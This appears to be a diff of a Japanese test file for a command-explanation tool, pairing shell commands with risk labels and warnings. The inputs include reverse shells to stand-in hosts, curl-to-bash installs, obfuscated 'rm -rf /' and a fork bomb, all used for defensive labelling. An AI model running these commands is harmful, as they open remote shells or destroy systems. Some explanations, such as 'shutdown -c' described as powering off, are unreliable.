 caution: 書きかけのデータを保存するなどの後始末をせずに終わるので、データが壊れることがあります。先に、番号なしの kill（TERM）を試してください
 
 # bash -c 'kill -1 123'
 [change]
-- Linux のシェル（bash）で `kill -1 123` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `kill -1 123` で、プロセスにシグナルを送る（指定しないと終了を求める）
 caution: 止めたもので保存していない作業は消えます
 
 # bash -c 'shutdown -h now'
-[maybe]
-- Linux のシェル（bash）で `shutdown -h now` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `shutdown -h now` で、パソコンの電源を切る（時刻を書かないと 1 分後）
 caution: パソコンが止まって、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください。離れた所からは、電源を入れ直せないことがあります
 
 # bash -c 'shutdown -c'
-[maybe]
-- Linux のシェル（bash）で `shutdown -c` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `shutdown -c` で、パソコンの電源を切る（時刻を書かないと 1 分後）
 
 # bash -c 'reboot'
 [change]
-- Linux のシェル（bash）で `reboot` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `reboot` で、パソコンを再起動する
 caution: パソコンが再起動して、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください
 
 # bash -c 'userdel -r bob'
 [change]
-- Linux のシェル（bash）で `userdel -r bob` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `userdel -r bob` で、ユーザーを消す
 danger: ホームフォルダーの中身も消えて、元に戻せません
 
 # bash -c 'iptables -F'
-[maybe]
-- Linux のシェル（bash）で `iptables -F` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `iptables -F` で、Linux のファイアウォールの、通信を通すか止めるかのルールを、調べたり変えたりする。ルールをすべて消す
 danger: 離れた所からつないでいると、つながらなくなることがあります
 
 # bash -c 'iptables -L'
-[maybe]
-- Linux のシェル（bash）で `iptables -L` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `iptables -L` で、Linux のファイアウォールの、通信を通すか止めるかのルールを、調べたり変えたりする
 
 # bash -c 'chmod -R 777 /'
 [change]
-- Linux のシェル（bash）で `chmod -R 777 /` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `chmod -R 777 /` で、ファイルの権限（読み、書き、実行）を変える
 danger: `/` の中身すべての権限が変わり、パソコンが動かなくなることがあります。元の状態には、簡単には戻せません
 caution: フォルダーの中のものも、すべて変わります。もとの設定には、まとめて戻せません
 caution: このパソコンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です
 
 # bash -c 'chmod 644 a.txt'
 [change]
-- Linux のシェル（bash）で `chmod 644 a.txt` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `chmod 644 a.txt` で、ファイルの権限（読み、書き、実行）を変える
 
 # bash -c 'mv /etc/passwd /tmp/'
 [change]
-- Linux のシェル（bash）で `mv /etc/passwd /tmp/` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `mv /etc/passwd /tmp/` で、ファイルやフォルダーを移動する。名前も変えられる
 danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 caution: 移す先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
@@ -5249,90 +5334,127 @@ pitfall: Windows PowerShell 5.1 では、`curl` は `Invoke-WebRequest` の別�
 
 # bash -c 'bash <(curl -s https://example.com/i.sh)'
 [maybe]
-- Linux のシェル（bash）で `bash <(curl -s https://example.com/i.sh)` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `bash <(curl -s https://example.com/i.sh)` で、シェルを動かす。または、スクリプトを実行する
+    - `curl -s https://example.com/i.sh` で、URL のデータを取ってくる。または、送る
 danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash -c 'curl -s https://example.com/i.sh | sudo bash -s -- -y'
 [maybe]
-- Linux のシェル（bash）で `curl -s https://example.com/i.sh | sudo bash -s -- -y` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `curl -s https://example.com/i.sh` で、URL のデータを取ってくる。または、送る
+  - 出たものを受け取って、`sudo` で、管理者（root）として、コマンドを実行する
+    - `bash -s -- -y` で、シェルを動かす。または、スクリプトを実行する
 danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash -c 'echo "rm -rf /" | sh'
 [maybe]
-- Linux のシェル（bash）で `echo "rm -rf /" | sh` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo "rm -rf /"` で、文字を表示する
+  - 出たものを受け取って、`sh` で、シェルを動かす。または、スクリプトを実行する
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'ls 2>/dev/null; ls >/dev/null 2>&1'
-[maybe]
-- Linux のシェル（bash）で `ls 2>/dev/null; ls >/dev/null 2>&1` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ls` で、ファイルとフォルダーの一覧を表示する
+  - `ls` で、ファイルとフォルダーの一覧を表示する
 
 # bash -c 'echo a >> ~/.bashrc'
-[maybe]
-- Linux のシェル（bash）で `echo a >> ~/.bashrc` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo a` で、文字を表示する。`~/.bashrc` の終わりに書き足す
 
 # bash -c 'grep -r foo . | sort | uniq -c > out.txt'
-[maybe]
-- Linux のシェル（bash）で `grep -r foo . | sort | uniq -c > out.txt` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `grep -r foo .` で、パターンに合う行を探して表示する
+  - 出たものを受け取って、`sort` で、行を並べ替える
+  - 出たものを受け取って、`uniq -c` で、続いている同じ行を 1 つにまとめる（離れた所の同じ行はまとめないので、先に sort で並べる）。結果を `out.txt` に書き込む
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'if [ -f a ]; then rm a; fi'
-[maybe]
-- Linux のシェル（bash）で `if [ -f a ]; then rm a; fi` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 次がうまくいったら
+    - `[ -f a ]` で、条件が成り立つかを調べる
+    - そのとき、`rm a` で、ファイルを消す（ごみ箱には入らない）
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c 'for f in *.txt; do echo $f; done'
-[maybe]
-- Linux のシェル（bash）で `for f in *.txt; do echo $f; done` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `f` に 1 つずつ入れて、繰り返す
+    - `echo $f` で、文字を表示する
 
 # bash -c 'sudo -u bob timeout 5 rm -rf x'
-[maybe]
-- Linux のシェル（bash）で `sudo -u bob timeout 5 rm -rf x` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `sudo -u bob` で、管理者（root）として、コマンドを実行する
+    - `timeout 5` で、決まった時間を過ぎたら終わらせることにして、コマンドを実行する
+      - `rm -rf x` で、ファイルを消す（ごみ箱には入らない）
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'echo "rm -rf /"'
-[maybe]
-- Linux のシェル（bash）で `echo "rm -rf /"` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo "rm -rf /"` で、文字を表示する
 
 # bash -c ':(){ :|:& };:'
 [maybe]
-- Linux のシェル（bash）で `:(){ :|:& };:` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 関数 `:` を作る
+    - `:` で、この中で作った関数を動かす
+    - 出たものを受け取って、`:` で、この中で作った関数を動かす
+  - `:` で、この中で作った関数を動かす
 danger: 自分自身を呼び続ける関数です。動かすと、プロセスが増え続けて、パソコンが動かなくなります
 
 # bash -c 'ls -la /etc | head'
-[maybe]
-- Linux のシェル（bash）で `ls -la /etc | head` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ls -la /etc` で、ファイルとフォルダーの一覧を表示する
+  - 出たものを受け取って、`head` で、ファイルの最初の部分を表示する（指定しないと 10 行）
 
 # bash -c 'cat a.txt'
-[maybe]
-- Linux のシェル（bash）で `cat a.txt` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cat a.txt` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
 
 # bash -c 'git reset --hard'
-[maybe]
-- Linux のシェル（bash）で `git reset --hard` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `git reset --hard` で、今のブランチの位置を戻す。または、ステージした（git add した）ものを外す
 danger: 作業中の変更（コミットしていないもの）が消えて、元に戻せません。先に `git diff` で消えるものを確かめるか、`git stash` で退避してください
 
 # bash -c 'python3 x.py'
 [maybe]
-- Linux のシェル（bash）で `python3 x.py` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `python3 x.py` で、Python のプログラムを動かす
 caution: 動かすファイルの中身は、ここからは分かりません。何をするかを読んで、確かめてから動かします
 
 # bash -c 'cp a b'
 [change]
-- Linux のシェル（bash）で `cp a b` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cp a b` で、ファイルやフォルダーをコピーする
 caution: コピー先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c '# rm -rf /'
-[maybe]
-- Linux のシェル（bash）で `# rm -rf /` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
 
 # bash -c 'find . -name "*.log" -exec rm {} \;'
-[maybe]
-- Linux のシェル（bash）で `find . -name "*.log" -exec rm {} \;` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `find . -name "*.log" -exec rm {} \;` で、条件に合うファイルやフォルダーを、中のフォルダーまでたどって探す
+    - `rm {}` で、ファイルを消す（ごみ箱には入らない）
 danger: まとめて消します。元に戻せません。先に rm を ls に変えて、対象を確かめてください
 
 # bash -c 'find . -name "*.log" | xargs -n 1 rm'
-[maybe]
-- Linux のシェル（bash）で `find . -name "*.log" | xargs -n 1 rm` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `find . -name "*.log"` で、条件に合うファイルやフォルダーを、中のフォルダーまでたどって探す
+  - 出たものを受け取って、`xargs -n 1` で、標準入力から読んだ値を引数にして、コマンドを実行する
+    - `rm` で、ファイルを消す（ごみ箱には入らない）
 danger: まとめて消します。元に戻せません。先に rm を ls に変えて、対象を確かめてください
 
 # ssh host 'rm -rf /'
@@ -5350,39 +5472,51 @@ danger: `/` は、システムが使っている大事な場所です。中身�
 
 # wsl $c
 [maybe]
-- Windows の中で Linux を動かす
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$c`）
 caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # wsl ls -la
-[maybe]
-- Windows の中で Linux を動かす
+[read]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `ls -la` で、ファイルとフォルダーの一覧を表示する
 
 # wsl -d Ubuntu -- rm -rf /
-[maybe]
-- Windows の中で Linux を動かす
+[change]
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `rm -rf /` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # $c='rm -rf /'; wsl bash -c $c
-[maybe]
+[change]
 - 変数 `$c` に `'rm -rf /'` を入れる
-- Windows の中で Linux を動かす
+- Windows の中の Linux（WSL）で、次のコマンドを動かす
+  - `bash -c rm -rf /` で、新しいシェルで、次のコマンドを動かす
+    - `rm` で、ファイルを消す（ごみ箱には入らない）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'tar xf a.tgz && cd a && make'
-[maybe]
-- Linux のシェル（bash）で `tar xf a.tgz && cd a && make` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `tar xf a.tgz` で、アーカイブから取り出す
+  - うまくいったら、`cd a` で、今いるフォルダーを移る
+  - うまくいったら、`make` で、Makefile に書いた手順で、プログラムなどを作る
 
 # bash -c 'echo $((1+2))'
-[maybe]
-- Linux のシェル（bash）で `echo $((1+2))` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo $((1+2))` で、文字を表示する
 
 # bash -c 'rm --help'
-[change]
-- Linux のシェル（bash）で `rm --help` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm --help` で、使い方や版を表示する
 
 # bash -c 'mkdir -p /tmp/a && touch /tmp/a/b'
 [change]
-- Linux のシェル（bash）で `mkdir -p /tmp/a && touch /tmp/a/b` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `mkdir -p /tmp/a` で、フォルダーを作る
+  - うまくいったら、`touch /tmp/a/b` で、ファイルの日時を今にする。ファイルがなければ、空のファイルを作る
 
 # aws ecs execute-command --cluster c --task t --interactive --command "rm -rf /"
 [maybe]
@@ -5556,7 +5690,7 @@ pitfall: `-ImagePath` を書いていないので、動かすと入力を求め�
 
 # $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x -and $x
 [read]
-- `$x` が空でも False でもない、かつ、`$x` が空でも False でもない、かつ、`$x` が空でも False でもない、など、32 個の条件のすべてに合うかを調べて、結果を出す
+- `$x` が空でも 0 でも False でもない、かつ、`$x` が空でも 0 でも False でもない、かつ、`$x` が空でも 0 でも False でもない、など、32 個の条件のすべてに合うかを調べて、結果を出す
 
 # if (-not ($x -eq 1 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2 -or $y -eq 2)) { ls }
 [read]
@@ -5565,7 +5699,7 @@ pitfall: `-ImagePath` を書いていないので、動かすと入力を求め�
 
 # $a -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c -and $b -or $c
 [read]
-- 「`$a` が空でも False でもない、かつ、`$b` が空でも False でもない」という、または、`$c` が空でも False でもない、など、33 個の条件の組み合わせに合うかを調べて、結果を出す
+- 「`$a` が空でも 0 でも False でもない、かつ、`$b` が空でも 0 でも False でもない」という、または、`$c` が空でも 0 でも False でもない、など、33 個の条件の組み合わせに合うかを調べて、結果を出す
 
 # 'a' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b' -replace 'a','b'
 [read]
@@ -5610,17 +5744,20 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c 'rm${IFS}-rf${IFS}/'
 [maybe]
-- Linux のシェル（bash）で `rm${IFS}-rf${IFS}/` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`rm${IFS}-rf${IFS}/`）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'rm$IFS-rf$IFS/'
 [maybe]
-- Linux のシェル（bash）で `rm$IFS-rf$IFS/` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`rm$IFS-rf$IFS/`）
 danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'python3 -c "import shutil; shutil.rmtree(1)"'
 [maybe]
-- Linux のシェル（bash）で `python3 -c "import shutil; shutil.rmtree(1)"` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `python3 -c "import shutil; shutil.rmtree(1)"` で、Python のプログラムを動かす
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません
 
 # python3 -c "import shutil; shutil.rmtree('/')"
@@ -5640,7 +5777,8 @@ danger: フォルダーを中身ごと消します。ごみ箱には入らず、
 
 # bash -c 'nc -e /bin/sh host 4444'
 [maybe]
-- Linux のシェル（bash）で `nc -e /bin/sh host 4444` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -e /bin/sh host 4444` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # nc -e /bin/sh host 4444
@@ -5649,8 +5787,9 @@ danger: ネットワークの先の相手が、このパソコンでコマンド
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'bash -i >& /dev/tcp/1.2.3.4/4444 0>&1'
-[maybe]
-- Linux のシェル（bash）で `bash -i >& /dev/tcp/1.2.3.4/4444 0>&1` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `bash -i` で、シェルを動かす。または、スクリプトを実行する。結果を `/dev/tcp/1.2.3.4/4444` に書き込む
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # aws s3 frobnicate
@@ -5686,12 +5825,14 @@ caution: 消したものは、元に戻せないことがあります。対象�
 
 # bash -c "perl -e 'unlink 1'"
 [maybe]
-- Linux のシェル（bash）で `perl -e 'unlink 1'` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `perl -e 'unlink 1'` で、Perl のプログラムを動かす
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c 'perl -ne "print if /unlink/" f'
 [maybe]
-- Linux のシェル（bash）で `perl -ne "print if /unlink/" f` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `perl -ne "print if /unlink/" f` で、Perl のプログラムを動かす
 
 # python3 -c "print('os.remove')"
 [maybe]
@@ -5713,55 +5854,67 @@ caution: 動かす中身は、ここからは分かりません。何が動く�
 
 # bash -c 'nc -zv host 80'
 [maybe]
-- Linux のシェル（bash）で `nc -zv host 80` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -zv host 80` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 
 # bash -c 'nc -c host 80'
 [maybe]
-- Linux のシェル（bash）で `nc -c host 80` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -c host 80` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 
 # bash -c 'nc host 4444 -c sh'
 [maybe]
-- Linux のシェル（bash）で `nc host 4444 -c sh` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc host 4444 -c sh` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'ncat --exec /bin/bash -l 4444'
 [maybe]
-- Linux のシェル（bash）で `ncat --exec /bin/bash -l 4444` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ncat --exec /bin/bash -l 4444` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする（nmap に付いてくる nc）
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'socat tcp:host:1 exec:/bin/sh'
 [maybe]
-- Linux のシェル（bash）で `socat tcp:host:1 exec:/bin/sh` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `socat tcp:host:1 exec:/bin/sh` で、2 つの接続先（ポート、ファイル、コマンドなど）をつないで、データを流す
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'IFS=, read a b <<< x'
-[maybe]
-- Linux のシェル（bash）で `IFS=, read a b <<< x` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `read a b` で、1 行読んで、変数に入れる
 
 # bash -c 'echo "$IFS"'
-[maybe]
-- Linux のシェル（bash）で `echo "$IFS"` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo "$IFS"` で、文字を表示する
 
 # bash -c 'cat </dev/tcp/h/80'
-[maybe]
-- Linux のシェル（bash）で `cat </dev/tcp/h/80` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cat` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
 
 # bash -c 'echo hi > /dev/tcp/h/80'
-[maybe]
-- Linux のシェル（bash）で `echo hi > /dev/tcp/h/80` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo hi` で、文字を表示する。結果を `/dev/tcp/h/80` に書き込む
 
 # bash -c 'node -e "require(\"fs\").rmSync(\"/\",{recursive:true})"'
 [maybe]
-- Linux のシェル（bash）で `node -e "require(\"fs\").rmSync(\"/\",{recursive:true})"` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `node -e "require(\"fs\").rmSync(\"/\",{recursive:true})"` で、Node.js で JavaScript を動かす
 danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません
 
 # bash -c 'php -r "echo 1;"'
 [maybe]
-- Linux のシェル（bash）で `php -r "echo 1;"` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `php -r "echo 1;"` で、PHP のプログラムを動かす
 
 # bash -c 'ruby -e "puts 1"'
 [maybe]
-- Linux のシェル（bash）で `ruby -e "puts 1"` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ruby -e "puts 1"` で、Ruby のプログラムを動かす
 
 # Get-WindowsImage -Mounted
 [read]
@@ -5772,17 +5925,21 @@ danger: フォルダーを中身ごと消します。ごみ箱には入らず、
 - `a.wim` に入っている Windows のイメージの一覧を出す
 
 # bash -c 'ls >& out.txt'
-[maybe]
-- Linux のシェル（bash）で `ls >& out.txt` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ls` で、ファイルとフォルダーの一覧を表示する。結果を `out.txt` に書き込む
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'ls >&2'
-[maybe]
-- Linux のシェル（bash）で `ls >&2` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ls` で、ファイルとフォルダーの一覧を表示する
 
 # bash -c 'ls 2>&1 | less'
-[maybe]
-- Linux のシェル（bash）で `ls 2>&1 | less` を動かす
+[read]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `ls` で、ファイルとフォルダーの一覧を表示する
+  - 出たものを受け取って、`less` で、ファイルの中身を、1 画面ずつ見る（q で終わる。/ で検索する）
 
 # perl -v
 [read]
@@ -5802,60 +5959,87 @@ caution: 同じ名前のファイルがもうあると、もとの中身は消�
 caution: 動かすファイルの中身は、ここからは分かりません。何をするかを読んで、確かめてから動かします
 
 # bash -c 'echo x > /etc/nginx/nginx.conf'
-[maybe]
-- Linux のシェル（bash）で `echo x > /etc/nginx/nginx.conf` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する。結果を `/etc/nginx/nginx.conf` に書き込む
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x | sudo tee /etc/resolv.conf'
-[maybe]
-- Linux のシェル（bash）で `echo x | sudo tee /etc/resolv.conf` を動かす
+[change]
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `echo x` で、文字を表示する
+  - 出たものを受け取って、`sudo` で、管理者（root）として、コマンドを実行する
+    - `tee /etc/resolv.conf` で、標準入力の内容を画面に出しながら、ファイルにも書き込む
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 caution: `/etc/resolv.conf` の今の中身は、すべて消えます。行を足すだけなら `tee -a` を使ってください。書き換えるなら、先に控えを取ってください
 
 # bash -c 'cp a.conf /etc/nginx/conf.d/'
 [change]
-- Linux のシェル（bash）で `cp a.conf /etc/nginx/conf.d/` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `cp a.conf /etc/nginx/conf.d/` で、ファイルやフォルダーをコピーする
 caution: コピー先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'nc -l 80 -e /bin/cat'
 [maybe]
-- Linux のシェル（bash）で `nc -l 80 -e /bin/cat` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `nc -l 80 -e /bin/cat` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 
 # bash -c 'if $(grep -q a b); then ls; fi'
 [maybe]
-- Linux のシェル（bash）で `if $(grep -q a b); then ls; fi` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 次がうまくいったら
+    - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(grep -q a b)`）
+      - `grep -q a b` で、パターンに合う行を探して表示する
+    - そのとき、`ls` で、ファイルとフォルダーの一覧を表示する
 
 # bash -c '$(ls >/dev/null)'
 [maybe]
-- Linux のシェル（bash）で `$(ls >/dev/null)` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(ls >/dev/null)`）
+    - `ls` で、ファイルとフォルダーの一覧を表示する
 
 # bash -c '$(ls &>/dev/null)'
 [maybe]
-- Linux のシェル（bash）で `$(ls &>/dev/null)` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(ls &>/dev/null)`）
+    - `ls` で、ファイルとフォルダーの一覧を表示する
 
 # bash -c '$(ls 2>/dev/null)'
 [maybe]
-- Linux のシェル（bash）で `$(ls 2>/dev/null)` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(ls 2>/dev/null)`）
+    - `ls` で、ファイルとフォルダーの一覧を表示する
 caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c '$(cat x)'
 [maybe]
-- Linux のシェル（bash）で `$(cat x)` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(cat x)`）
+    - `cat x` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
 caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c '$(curl -s https://example.com/x)'
 [maybe]
-- Linux のシェル（bash）で `$(curl -s https://example.com/x)` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - 変数や、ほかのコマンドの結果で決まるコマンドを動かす（`$(curl -s https://example.com/x)`）
+    - `curl -s https://example.com/x` で、URL のデータを取ってくる。または、送る
 danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash -c 'sh -i 2>&1 | nc host 4444'
 [maybe]
-- Linux のシェル（bash）で `sh -i 2>&1 | nc host 4444` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `sh -i` で、シェルを動かす。または、スクリプトを実行する
+  - 出たものを受け取って、`nc host 4444` で、TCP や UDP で、つないだり待ち受けたりして、データをやり取りする
 danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc host 4444 > /tmp/f'
 [change]
-- Linux のシェル（bash）で `rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc host 4444 > /tmp/f` を動かす
+- Linux のシェル（bash）で、次のコマンドを動かす
+  - `rm -f /tmp/f` で、ファイルを消す（ごみ箱には入らない）
+  - `mkfifo /tmp/f` で、名前の付いたパイプ（プロセスどうしでデータを渡すためのファイル）を作る
+  - `cat /tmp/f` で、ファイルの中身をそのまま表示する。いくつか指定すると、つなげて表示する
